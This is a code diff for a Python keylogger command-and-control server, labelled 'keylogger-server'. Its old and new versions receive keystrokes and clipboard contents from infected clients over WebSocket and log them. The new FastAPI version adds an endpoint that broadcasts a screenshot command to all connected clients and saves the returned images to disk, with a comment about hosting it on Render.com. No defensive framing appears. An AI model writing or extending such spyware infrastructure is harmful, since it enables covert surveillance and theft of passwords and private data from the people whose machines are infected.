@@ -1,54 +1,94 @@
-import asyncio
-import websockets
-import json
+from fastapi import FastAPI, WebSocket, WebSocketDisconnect
+from typing import List
+import uvicorn
+import logging
+import base64
 import os
+import json
 from datetime import datetime
 
-# Configuration
-HOST = "0.0.0.0"  # Listen on all available interfaces
-PORT = int(os.environ.get("PORT", 8765))
+# Setup logging
+logging.basicConfig(level=logging.INFO)
+logger = logging.getLogger("keylogger-server")
 
-async def handle_client(websocket, path=None):
-  
-    client_address = websocket.remote_address
-    print(f"[*] New connection established from {client_address}")
-    
-    try:
-        async for message in websocket:
+app = FastAPI()
+
+# Connection Management (The Registry)
+class ConnectionManager:
+    def __init__(self):
+        self.active_connections: List[WebSocket] = []
+
+    async def connect(self, websocket: WebSocket):
+        await websocket.accept()
+        self.active_connections.append(websocket)
+        logger.info(f"Client connected. Total active connections: {len(self.active_connections)}")
+
+    def disconnect(self, websocket: WebSocket):
+        if websocket in self.active_connections:
+            self.active_connections.remove(websocket)
+            logger.info(f"Client disconnected. Total active connections: {len(self.active_connections)}")
+
+    async def broadcast(self, message: dict):
+        for connection in self.active_connections:
             try:
-                data = json.loads(message)
-                timestamp = datetime.now().strftime("%Y-%m-%d %H:%M:%S")
-                
-                msg_type = data.get("type", "unknown")
-                content = data.get("data", "")
-                
-                if msg_type == "keystrokes":
-                    print(f"[{timestamp}] [KEYS] {client_address}: {content}", flush=True)
-                    await websocket.send(json.dumps({"status": "ACK", "type": "keystrokes"}))
-                elif msg_type == "clipboard":
-                    print(f"[{timestamp}] [CLIP] {client_address}: {content}", flush=True)
-                    await websocket.send(json.dumps({"status": "ACK", "type": "clipboard"}))
-                else:
-                    print(f"[{timestamp}] [DATA] {client_address}: {content}", flush=True)
-                    await websocket.send(json.dumps({"status": "ACK", "type": "data"}))
-                    
-            except json.JSONDecodeError:
-                print(f"[-] Received non-JSON message from {client_address}: {message}")
-                
-    except websockets.exceptions.ConnectionClosed:
-        print(f"[*] Connection closed by {client_address}")
-    except Exception as e:
-        print(f"[-] Error handling client {client_address}: {e}")
+                await connection.send_json(message)
+            except Exception as e:
+                logger.error(f"Error sending message to a client: {e}")
 
-async def main():
-    print(f"[*] Starting Server on {HOST}:{PORT}...")
-    print("[*] Waiting for clients to connect...")
+manager = ConnectionManager()
+
+@app.get("/trigger-screenshot")
+async def trigger_screenshot():
+    """
+    HTTP endpoint to trigger a screenshot on all connected clients.
+    """
+    if not manager.active_connections:
+        return {"status": "error", "message": "No clients connected"}
     
-    async with websockets.serve(handle_client, HOST, PORT):
-        await asyncio.Future()  # Run forever
+    await manager.broadcast({"command": "take_screenshot"})
+    logger.info(f"Screenshot signal sent to {len(manager.active_connections)} clients")
+    return {"status": "success", "message": "Screenshot signal sent to all clients"}
+
+@app.websocket("/ws")
+async def websocket_endpoint(websocket: WebSocket):
+    await manager.connect(websocket)
+    client_address = "Unknown" # FastAPI WebSocket doesn't provide remote_address easily
+    try:
+        while True:
+            # Wait for messages from the client
+            data = await websocket.receive_json()
+            timestamp = datetime.now().strftime("%Y-%m-%d %H:%M:%S")
+            
+            msg_type = data.get("type", "unknown")
+            content = data.get("data", "")
+            
+            if msg_type == "screenshot":
+                image_b64 = content
+                filename = f"screenshot_{int(datetime.now().timestamp())}.png"
+                with open(filename, "wb") as f:
+                    f.write(base64.b64decode(image_b64))
+                logger.info(f"[{timestamp}] [SCREENSHOT] Saved as {filename}")
+                await websocket.send_json({"status": "ACK", "type": "screenshot"})
+            
+            elif msg_type == "keystrokes":
+                logger.info(f"[{timestamp}] [KEYS] {client_address}: {content}")
+                await websocket.send_json({"status": "ACK", "type": "keystrokes"})
+                
+            elif msg_type == "clipboard":
+                logger.info(f"[{timestamp}] [CLIP] {client_address}: {content}")
+                await websocket.send_json({"status": "ACK", "type": "clipboard"})
+                
+            else:
+                logger.info(f"[{timestamp}] [DATA] {client_address}: {content}")
+                await websocket.send_json({"status": "ACK", "type": "data"})
+                
+    except WebSocketDisconnect:
+        manager.disconnect(websocket)
+    except Exception as e:
+        logger.error(f"WebSocket error: {e}")
+        manager.disconnect(websocket)
 
 if __name__ == "__main__":
-    try:
-        asyncio.run(main())
-    except KeyboardInterrupt:
-        print("\n[*] Server shutting down.")
+    # Render.com usually provides a PORT environment variable
+    port = int(os.environ.get("PORT", 8765))
+    uvicorn.run(app, host="0.0.0.0", port=port)
